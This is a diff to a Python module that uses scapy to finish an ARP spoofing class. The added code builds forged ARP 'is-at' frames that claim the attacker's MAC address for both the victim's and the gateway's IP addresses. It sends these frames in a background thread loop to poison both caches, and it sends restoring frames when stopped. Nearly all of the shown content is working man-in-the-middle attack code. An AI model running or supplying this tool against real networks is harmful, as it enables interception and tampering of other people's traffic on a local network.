@@ -11,7 +11,7 @@ from scapy.packet import Packet
 
 from .utils import *
 
-# from scapy.sendrecv import sendp, srp
+from scapy.sendrecv import sendp, srp
 
 
 # ---relevant concepts:---
@@ -49,52 +49,66 @@ class Spoofer:
             restore_count  # number of restoration packets sent when stopping
         )
 
+        # threading
+        self._thread: threading.Thread | None = None
+        self._stop = threading.Event()
+
         # resolve targets
         self.attacker_mac = get_if_hwaddr(self.iface)
         self.victim_mac = resolve_mac(self.target_ip, self.iface)
         self.gateway_mac = resolve_mac(self.gateway_ip, self.iface)
 
-    def poison(self, target_ip: str, target_mac: str, spoofed_ip: str) -> Packet:
-        # builds a raw ethernet frame with an ARP "is-at" (op) payload
+    def _build_arp_frames(self, poison: bool = True) -> list[Packet]:
+        # use real values if poison is false
+        victim_hwsrc = self.attacker_mac if poison else self.gateway_mac
+        gateway_hwsrc = self.attacker_mac if poison else self.victim_mac
+
+        # builds raw ethernet frames with an ARP "is-at" (op) payload
         # psrc= src protocol addr (IP addr)
         # hwsrc= src hardware addr (MAC addr) .. the rest are self-explanatory
-        return Ether(src=self.attacker_mac, dst=target_mac) / ARP(
+        victim_frame = Ether(src=victim_hwsrc, dst=self.victim_mac) / ARP(
             op=ARP_IS_AT,
-            psrc=spoofed_ip,
-            hwsrc=self.attacker_mac,
-            pdst=target_ip,
-            hwdst=target_mac,
+            psrc=self.gateway_ip,
+            hwsrc=victim_hwsrc,
+            pdst=self.target_ip,
+            hwdst=self.victim_mac,
         )
-
-    def restore(
-        self, target_ip: str, target_mac: str, real_ip: str, real_mac: str
-    ) -> Packet:
-        # functions the same as `posion`
-        # restores arp cache to normal
-        return Ether(src=real_mac, dst=target_mac) / ARP(
+        gateway_frame = Ether(src=gateway_hwsrc, dst=self.gateway_mac) / ARP(
             op=ARP_IS_AT,
-            psrc=real_ip,
-            hwsrc=real_mac,
-            pdst=target_ip,
-            hwdst=target_mac,
+            psrc=self.target_ip,
+            hwsrc=gateway_hwsrc,
+            pdst=self.gateway_ip,
+            hwdst=self.gateway_mac,
         )
+        return [victim_frame, gateway_frame]
 
-    def _run(self) -> None:
-        victim_frame = self.poison(self.target_ip, self.victim_mac, self.gateway_ip)
-        gateway_frame = self.poison(self.gateway_ip, self.gateway_mac, self.target_ip)
+    def _poison(self) -> None:
+        arp_frames = self._build_arp_frames(poison=True)
 
-        # TODO: impl
-        # loop until stopped, sleeping `self.interval` on each iteration
-        # loop must be thread aware and stop gracefully when it's thread is stopped
+        while not self._stop.is_set():
+            sendp(arp_frames, iface=self.iface)
+            # effectively time.sleep() but interrupts when the thread stops
+            self._stop.wait(self.interval)
 
     def start(self) -> None:
         """Begin poisoning both directions in a background thread."""
-        # TODO: impl
-        # spawn a thread or raise if one is running
-        # thread should gracefully exit with the tool's main thread
+        if self._thread and self._thread.is_alive():
+            raise RuntimeError("cannot start a Spoofer that is already running.")
+        # daemon=True makes _poison exit with the main thread
+        self._thread = threading.Thread(target=self._poison, daemon=True)
+        self._thread.start()
+
+    def _cure(self) -> None:
+        """Construct restoring ARP frames and 'cure' the cache of the victim"""
+        arp_frames = self._build_arp_frames(poison=False)
+        for _ in range(self.restore_count):
+            sendp(arp_frames, iface=self.iface)
+            time.sleep(0.5)
 
     def stop(self) -> None:
         """Stop poisoning and restore both caches to their real mappings."""
-        # TODO: impl
-        # signal poisoning loop to stop, join back into main thread
-        # restore true ARP cache on victim machine (following restore_count)
+        self._stop.set()
+        if self._thread:
+            self._thread.join()
+            self._thread = None
+        self._cure()
